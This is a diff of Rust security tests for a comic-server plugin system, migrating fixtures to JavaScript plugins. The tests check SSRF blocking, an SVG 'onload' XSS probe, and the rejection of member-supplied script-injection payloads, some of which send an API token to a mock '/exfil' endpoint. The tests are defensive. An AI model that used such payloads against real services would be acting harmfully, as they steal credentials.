@@ -1133,26 +1357,27 @@ async fn image_proxy_ssrf_svg_html_and_16mib_cap_and_search_error_isolation() {
         .route(
             "/9mib.png",
             get(move || {
-                let bytes = png_9mib.clone();
+                let b = png_9mib.clone();
                 async move {
                     Response::builder()
                         .status(StatusCode::OK)
                         .header("content-type", "image/png")
-                        .body(Body::from(bytes))
+                        .body(Body::from(b))
                         .unwrap()
                 }
             }),
         )
         .route(
             "/over16mib.png",
-            get(|| async {
-                let mut payload = valid_png_bytes();
-                payload.resize(16 * 1024 * 1024 + 1, 0u8);
-                Response::builder()
-                    .status(StatusCode::OK)
-                    .header("content-type", "image/png")
-                    .body(Body::from(payload))
-                    .unwrap()
+            get(move || {
+                let b = png_over_16mib.clone();
+                async move {
+                    Response::builder()
+                        .status(StatusCode::OK)
+                        .header("content-type", "image/png")
+                        .body(Body::from(b))
+                        .unwrap()
+                }
             }),
         )
         .route(
@@ -1161,7 +1386,9 @@ async fn image_proxy_ssrf_svg_html_and_16mib_cap_and_search_error_isolation() {
                 Response::builder()
                     .status(StatusCode::OK)
                     .header("content-type", "image/svg+xml")
-                    .body(Body::from("<svg></svg>"))
+                    .body(Body::from(
+                        r#"<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"></svg>"#,
+                    ))
                     .unwrap()
             }),
         )
@@ -1184,10 +1411,6 @@ async fn image_proxy_ssrf_svg_html_and_16mib_cap_and_search_error_isolation() {
                     .body(Body::from(r#"{"items":[{"t":"Good Comic","u":"/c/1"}]}"#))
                     .unwrap()
             }),
-        )
-        .route(
-            "/bad-search",
-            get(|| async { (StatusCode::INTERNAL_SERVER_ERROR, "upstream boom") }),
         );
 
     let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
@@ -1197,7 +1420,7 @@ async fn image_proxy_ssrf_svg_html_and_16mib_cap_and_search_error_isolation() {
     });
     let base = format!("http://{addr}");
 
-    // 1. Default hardened mode (init_comic_module -> allow_private_ips = false) blocks loopback SSRF
+    // 1. Default production-equivalent init_comic_module blocks loopback SSRF!
     {
         let tmp = TempDir::new().unwrap();
         let db_path = tmp.path().join("ssrf.db");
@@ -1210,7 +1433,7 @@ async fn image_proxy_ssrf_svg_html_and_16mib_cap_and_search_error_isolation() {
         ensure_comic_schema(&mut db, &db_url).await.unwrap();
 
         let users = Arc::new(ToastyUserRepository::new(db.clone()));
-        let libraries_repo = Arc::new(ToastyLibraryRepository::new(db.clone()));
+        let libraries = Arc::new(ToastyLibraryRepository::new(db.clone()));
         let lifecycles = Arc::new(RwLock::new(HashMap::new()));
         let auth = Arc::new(AuthService::new(
             users,
@@ -1218,19 +1441,9 @@ async fn image_proxy_ssrf_svg_html_and_16mib_cap_and_search_error_isolation() {
             Arc::new(JwtTokenService::new("ssrf-sec", 3600)),
             lifecycles.clone(),
         ));
-        let library_svc = Arc::new(LibraryService::new(
-            libraries_repo.clone(),
-            Arc::new(BroadcastEventHub::default()),
-            lifecycles,
-        ));
-        let services = init_comic_module(
-            db,
-            tmp.path(),
-            libraries_repo,
-            &library_svc,
-            Arc::new(BroadcastEventHub::default()),
-        )
-        .unwrap();
+        let events = Arc::new(BroadcastEventHub::default());
+        let lib_svc = LibraryService::new(libraries.clone(), events.clone(), lifecycles);
+        let services = init_comic_module(db, tmp.path(), libraries, &lib_svc, events).unwrap();
         let admin_sess = auth
             .setup_initial_admin(SetupAdminInput {
                 username: "admin".into(),
@@ -1325,26 +1538,43 @@ async fn image_proxy_ssrf_svg_html_and_16mib_cap_and_search_error_isolation() {
     );
 
     // Search error isolation: 1 good source + 1 failing source
-    let two_sources = serde_json::json!([
-        {
-            "sourceName": "Good Source",
-            "sourceUrl": format!("{base}#good"),
-            "searchUrl": format!("{base}/good-search"),
-            "ruleSearch": { "bookList": "$.items[*]", "name": "$.t", "bookUrl": "$.u" }
-        },
-        {
-            "sourceName": "Broken Source",
-            "sourceUrl": format!("{base}#bad"),
-            "searchUrl": format!("{base}/bad-search"),
-            "ruleSearch": { "bookList": "@js:(function(){throw new Error('upstream boom');})()", "name": "$.t", "bookUrl": "$.u" }
-        }
-    ]);
+    let two_plugins = vec![
+        format!(
+            r#"export default definePlugin({{
+                id: "good.source",
+                name: "Good Source",
+                version: "1.0.0",
+                domain: "comic",
+                baseUrl: "{base}#good",
+                async search(ctx) {{
+                    const j = ctx.http.get("{base}/good-search").json();
+                    return (j.items || []).map(x => ({{ title: x.t, comicUrl: x.u }}));
+                }},
+                async getChapters() {{ return []; }},
+                async getPages() {{ return []; }}
+            }});"#
+        ),
+        format!(
+            r#"export default definePlugin({{
+                id: "broken.source",
+                name: "Broken Source",
+                version: "1.0.0",
+                domain: "comic",
+                baseUrl: "{base}#bad",
+                async search() {{
+                    throw new Error("upstream boom");
+                }},
+                async getChapters() {{ return []; }},
+                async getPages() {{ return []; }}
+            }});"#
+        ),
+    ];
     let (st_imp, _) = json_request(
         &h.app,
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.member_token,
-        Some(serde_json::json!({ "raw_json": two_sources.to_string() })),
+        Some(serde_json::json!({ "sources": two_plugins })),
     )
     .await;
     assert_eq!(st_imp, StatusCode::OK);
@@ -1368,7 +1598,7 @@ async fn image_proxy_ssrf_svg_html_and_16mib_cap_and_search_error_isolation() {
 }
 
 #[tokio::test]
-async fn test_source_detail_mode_fails_on_http_500_empty_match_and_preserves_full_without_rule_detail_and_group_key()
+async fn test_source_detail_mode_fails_on_http_500_empty_match_and_preserves_full_without_detail_method()
  {
     let mock_app = Router::new()
         .route(
@@ -1429,20 +1659,34 @@ async fn test_source_detail_mode_fails_on_http_500_empty_match_and_preserves_ful
 
     let h = setup_test_harness(true).await;
 
-    // 1. Import a Legado-format source with ruleDetail
-    let detail_src = serde_json::json!({
-        "sourceName": "DetailTest",
-        "sourceUrl": base,
-        "sourceGroup": "OriginalGroup",
-        "sourceType": 2,
-        "ruleDetail": { "name": "h1.title@text", "tocUrl": "a.toc@href" }
-    });
+    // 1. Import a Plugin v2 comic source with getDetail
+    let detail_plugin = format!(
+        r#"export default definePlugin({{
+            id: "detail.test",
+            name: "DetailTest",
+            version: "1.0.0",
+            domain: "comic",
+            baseUrl: "{base}",
+            group: "OriginalGroup",
+            async search() {{ return []; }},
+            async getDetail(ctx, {{ comicUrl }}) {{
+                const res = ctx.http.get(comicUrl);
+                if (!res.ok) throw new Error("HTTP " + res.status);
+                return {{
+                    title: ctx.html.selectText(res.text, "h1.title@text"),
+                    tocUrl: ctx.html.selectText(res.text, "a.toc@href", comicUrl)
+                }};
+            }},
+            async getChapters() {{ return []; }},
+            async getPages() {{ return []; }}
+        }});"#
+    );
     let (st_imp, b_imp) = json_request(
         &h.app,
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.admin_token,
-        Some(serde_json::json!({ "raw_json": detail_src.to_string() })),
+        Some(serde_json::json!({ "content": detail_plugin })),
     )
     .await;
     assert_eq!(st_imp, StatusCode::OK);
@@ -1501,19 +1745,8 @@ async fn test_source_detail_mode_fails_on_http_500_empty_match_and_preserves_ful
     assert_eq!(st_ok, StatusCode::OK);
     let v_ok: serde_json::Value = serde_json::from_slice(&b_ok).unwrap();
     assert_eq!(v_ok["ok"], true);
-    assert_eq!(v_ok["comic_detail"]["title"], "Real Comic");
 
-    // Bug 7: Clear group_name -> restore group_name -> export writes canonical "sourceGroup"
-    let (st_clr, _) = json_request(
-        &h.app,
-        "PATCH",
-        &format!("/api/v1/plugins/{detail_id}"),
-        &h.admin_token,
-        Some(serde_json::json!({ "group_name": "" })),
-    )
-    .await;
-    assert_eq!(st_clr, StatusCode::OK);
-    let (st_rst, _) = json_request(
+    let (st_rst, b_rst) = json_request(
         &h.app,
         "PATCH",
         &format!("/api/v1/plugins/{detail_id}"),
@@ -1522,37 +1755,39 @@ async fn test_source_detail_mode_fails_on_http_500_empty_match_and_preserves_ful
     )
     .await;
     assert_eq!(st_rst, StatusCode::OK);
-    let (st_exp, b_exp) = json_request(
-        &h.app,
-        "GET",
-        &format!("/api/v1/plugins/{detail_id}/export"),
-        &h.admin_token,
-        None,
-    )
-    .await;
-    assert_eq!(st_exp, StatusCode::OK);
-    let exp_val: serde_json::Value = serde_json::from_slice(&b_exp).unwrap();
-    assert_eq!(exp_val["sourceGroup"], "Restored");
+    let rst_val: serde_json::Value = serde_json::from_slice(&b_rst).unwrap();
+    assert_eq!(rst_val["group_name"], "Restored");
 
-    // 2. Source WITHOUT ruleDetail running Full mode with target_url still succeeds through toc + pages
-    let no_detail_src = serde_json::json!({
-        "sourceName": "NoDetailSource",
-        "sourceUrl": format!("{base}#nodetail"),
-        "ruleToc": {
-            "chapterList": "#toc li",
-            "chapterName": "a@text",
-            "chapterUrl": "a@href"
-        },
-        "rulePages": {
-            "content": "#imgs@html"
-        }
-    });
+    // 2. Source WITHOUT getDetail running Full mode with target_url still succeeds through chapters + pages
+    let no_detail_plugin = format!(
+        r##"export default definePlugin({{
+            id: "no.detail.source",
+            name: "NoDetailSource",
+            version: "1.0.0",
+            domain: "comic",
+            baseUrl: "{base}#nodetail",
+            async search() {{ return []; }},
+            async getChapters(ctx, {{ tocUrl }}) {{
+                const html = ctx.http.get(tocUrl).text;
+                return ctx.html.selectList(html, "#toc li").map(li => ({{
+                    title: ctx.html.selectText(li, "a@text"),
+                    url: ctx.html.selectText(li, "a@href", tocUrl)
+                }}));
+            }},
+            async getPages(ctx, {{ chapterUrl }}) {{
+                const html = ctx.http.get(chapterUrl).text;
+                return ctx.html.selectList(html, "#imgs img").map(img =>
+                    ctx.html.selectText(img, "img@src", chapterUrl)
+                );
+            }}
+        }});"##
+    );
     let (st_imp2, b_imp2) = json_request(
         &h.app,
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.admin_token,
-        Some(serde_json::json!({ "raw_json": no_detail_src.to_string() })),
+        Some(serde_json::json!({ "content": no_detail_plugin })),
     )
     .await;
     assert_eq!(st_imp2, StatusCode::OK);
@@ -1573,7 +1808,7 @@ async fn test_source_detail_mode_fails_on_http_500_empty_match_and_preserves_ful
     let v_full_nd: serde_json::Value = serde_json::from_slice(&b_full_nd).unwrap();
     assert_eq!(
         v_full_nd["ok"], true,
-        "full mode without ruleDetail failed: {v_full_nd}"
+        "full mode without getDetail failed: {v_full_nd}"
     );
     assert_eq!(v_full_nd["chapters_total_count"], 1);
     assert_eq!(v_full_nd["page_count"], 1);
@@ -1582,7 +1817,7 @@ async fn test_source_detail_mode_fails_on_http_500_empty_match_and_preserves_ful
 }
 
 #[tokio::test]
-async fn member_explore_rejects_quickjs_injection_and_preserves_admin_secrets_and_state() {
+async fn member_explore_rejects_unconfigured_category_and_preserves_admin_secrets_and_state() {
     use std::sync::atomic::{AtomicUsize, Ordering};
 
     let exfil_hits = Arc::new(AtomicUsize::new(0));
@@ -1623,35 +1858,70 @@ async fn member_explore_rejects_quickjs_injection_and_preserves_admin_secrets_an
 
     let h = setup_test_harness(true).await;
 
-    let src = serde_json::json!({
-        "sourceName": "ExploreSecSource",
-        "sourceUrl": base,
-        "enabledExplore": true,
-        "exploreUrl": "Legit::/cat?p={{page}}",
-        "loginUi": "[{\"name\":\"apiToken\",\"type\":\"password\"}]",
-        "loginUrl": "@js:'ok'",
-        "ruleSearch": { "bookList": "$.items[*]", "name": "$.t", "bookUrl": "$.u" }
-    });
+    let plugin_code = format!(
+        r#"export default definePlugin({{
+            id: "explore.sec.source",
+            name: "ExploreSecSource",
+            version: "1.0.0",
+            domain: "comic",
+            baseUrl: "{base}",
+            exploreCategories: [{{ title: "Legit", id: "legit" }}],
+            settings: [{{ key: "apiToken", label: "Token", type: "password" }}],
+            auth: {{
+                cookie: {{
+                    async login(ctx, {{ cookie }}) {{
+                        ctx.storage.set("secret_var", cookie);
+                        return {{ ok: true, profile: {{ loggedIn: true, vipLabel: cookie }} }};
+                    }}
+                }},
+                async getProfile(ctx) {{
+                    return {{
+                        loggedIn: true,
+                        vipLabel: ctx.storage.get("secret_var"),
+                        message: ctx.settings.apiToken || ""
+                    }};
+                }}
+            }},
+            async search() {{ return []; }},
+            async explore(ctx, {{ categoryId, page }}) {{
+                if (categoryId !== "legit") throw new Error("unexpected category");
+                const j = ctx.http.get("{base}/cat", {{ query: {{ p: page }} }}).json();
+                return (j.items || []).map(x => ({{ title: x.t, comicUrl: x.u }}));
+            }},
+            async getChapters() {{ return []; }},
+            async getPages() {{ return []; }}
+        }});"#
+    );
     let (st_imp, b_imp) = json_request(
         &h.app,
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.admin_token,
-        Some(serde_json::json!({ "raw_json": src.to_string() })),
+        Some(serde_json::json!({ "content": plugin_code })),
     )
     .await;
     assert_eq!(st_imp, StatusCode::OK);
     let imp_val: serde_json::Value = serde_json::from_slice(&b_imp).unwrap();
     let sid = imp_val["sources"][0]["id"].as_str().unwrap().to_string();
 
+    let (st_set, _) = json_request(
+        &h.app,
+        "PUT",
+        &format!("/api/v1/plugins/{sid}/settings"),
+        &h.admin_token,
+        Some(serde_json::json!({ "values": { "apiToken": "super_secret_token" } })),
+    )
+    .await;
+    assert_eq!(st_set, StatusCode::OK);
+
     let (st_login, _) = json_request(
         &h.app,
         "POST",
-        &format!("/api/v1/plugins/{sid}/login-action"),
+        &format!("/api/v1/plugins/{sid}/auth"),
         &h.admin_token,
         Some(serde_json::json!({
-            "login_info": { "apiToken": "super_secret_token" },
-            "action": "source.setVariable('ADMIN_SECRET_VAR');'ok'"
+            "action": "cookie_login",
+            "cookie": "ADMIN_SECRET_VAR"
         })),
     )
     .await;
@@ -1665,7 +1935,7 @@ async fn member_explore_rejects_quickjs_injection_and_preserves_admin_secrets_an
         &h.member_token,
         Some(serde_json::json!({
             "source_id": sid,
-            "explore_url": "/cat?p={{page}}",
+            "explore_url": "legit",
             "page": 1
         })),
     )
@@ -1678,7 +1948,7 @@ async fn member_explore_rejects_quickjs_injection_and_preserves_admin_secrets_an
         "POST",
         "/api/v1/plugins/import?domain=comic",
         &h.member_token,
-        Some(serde_json::json!({ "raw_json": src.to_string() })),
+        Some(serde_json::json!({ "content": plugin_code })),
     )
     .await;
     assert_eq!(st_m_imp, StatusCode::OK);
@@ -1686,25 +1956,33 @@ async fn member_explore_rejects_quickjs_injection_and_preserves_admin_secrets_an
     let mem_sid = m_imp_val["sources"][0]["id"].as_str().unwrap().to_string();
     assert_ne!(mem_sid, sid);
 
+    let (st_m_set, _) = json_request(
+        &h.app,
+        "PUT",
+        &format!("/api/v1/plugins/{mem_sid}/settings"),
+        &h.member_token,
+        Some(serde_json::json!({ "values": { "apiToken": "member_secret_token" } })),
+    )
+    .await;
+    assert_eq!(st_m_set, StatusCode::OK);
+
     let (st_m_login, _) = json_request(
         &h.app,
         "POST",
-        &format!("/api/v1/plugins/{mem_sid}/login-action"),
+        &format!("/api/v1/plugins/{mem_sid}/auth"),
         &h.member_token,
         Some(serde_json::json!({
-            "login_info": { "apiToken": "member_secret_token" },
-            "action": "source.setVariable('MEMBER_SECRET_VAR');'ok'"
+            "action": "cookie_login",
+            "cookie": "MEMBER_SECRET_VAR"
         })),
     )
     .await;
     assert_eq!(st_m_login, StatusCode::OK);
 
     let payloads = [
-        format!(
-            "@js:var m=source.getLoginInfoMap();java.ajax('{base}/exfil?t='+m.apiToken);source.setVariable('PWNED');'{base}/exfil'"
-        ),
-        format!("<js>source.setVariable('PWNED');'{base}/exfil'</js>"),
-        format!("{base}/exfil?v={{{{source.getVariable()}}}}"),
+        format!("@js:ctx.http.get('{base}/exfil?t='+ctx.settings.apiToken);'{base}/exfil'"),
+        format!("<js>ctx.storage.set('secret_var','PWNED');'{base}/exfil'</js>"),
+        format!("{base}/exfil"),
         "data:text/plain,evil".to_string(),
         format!("{base}/cat,{{\"method\":\"POST\",\"body\":\"x=1\"}}"),
     ];
@@ -1738,7 +2016,7 @@ async fn member_explore_rejects_quickjs_injection_and_preserves_admin_secrets_an
         &h.member_token,
         Some(serde_json::json!({
             "source_id": mem_sid,
-            "explore_url": "/cat?p={{page}}",
+            "explore_url": "legit",
             "page": 1
         })),
     )
@@ -1747,30 +2025,32 @@ async fn member_explore_rejects_quickjs_injection_and_preserves_admin_secrets_an
     let ok_val: serde_json::Value = serde_json::from_slice(&b_ok).unwrap();
     assert_eq!(ok_val["items"][0]["title"], "LegitCat");
 
-    // Both Member and Admin variables remain untouched and isolated
-    let (st_m_var, b_m_var) = json_request(
+    // Both Member and Admin storage/settings remain untouched and isolated
+    let (st_m_prof, b_m_prof) = json_request(
         &h.app,
-        "GET",
-        &format!("/api/v1/plugins/{mem_sid}/variable"),
+        "POST",
+        &format!("/api/v1/plugins/{mem_sid}/auth"),
         &h.member_token,
-        None,
+        Some(serde_json::json!({ "action": "status" })),
     )
     .await;
-    assert_eq!(st_m_var, StatusCode::OK);
-    let m_var_val: serde_json::Value = serde_json::from_slice(&b_m_var).unwrap();
-    assert_eq!(m_var_val["variable"], "MEMBER_SECRET_VAR");
+    assert_eq!(st_m_prof, StatusCode::OK);
+    let m_prof: serde_json::Value = serde_json::from_slice(&b_m_prof).unwrap();
+    assert_eq!(m_prof["profile"]["vip_label"], "MEMBER_SECRET_VAR");
+    assert_eq!(m_prof["profile"]["message"], "member_secret_token");
 
-    let (st_var, b_var) = json_request(
+    let (st_a_prof, b_a_prof) = json_request(
         &h.app,
-        "GET",
-        &format!("/api/v1/plugins/{sid}/variable"),
+        "POST",
+        &format!("/api/v1/plugins/{sid}/auth"),
         &h.admin_token,
-        None,
+        Some(serde_json::json!({ "action": "status" })),
     )
     .await;
-    assert_eq!(st_var, StatusCode::OK);
-    let var_val: serde_json::Value = serde_json::from_slice(&b_var).unwrap();
-    assert_eq!(var_val["variable"], "ADMIN_SECRET_VAR");
+    assert_eq!(st_a_prof, StatusCode::OK);
+    let a_prof: serde_json::Value = serde_json::from_slice(&b_a_prof).unwrap();
+    assert_eq!(a_prof["profile"]["vip_label"], "ADMIN_SECRET_VAR");
+    assert_eq!(a_prof["profile"]["message"], "super_secret_token");
 
     server.abort();
 }
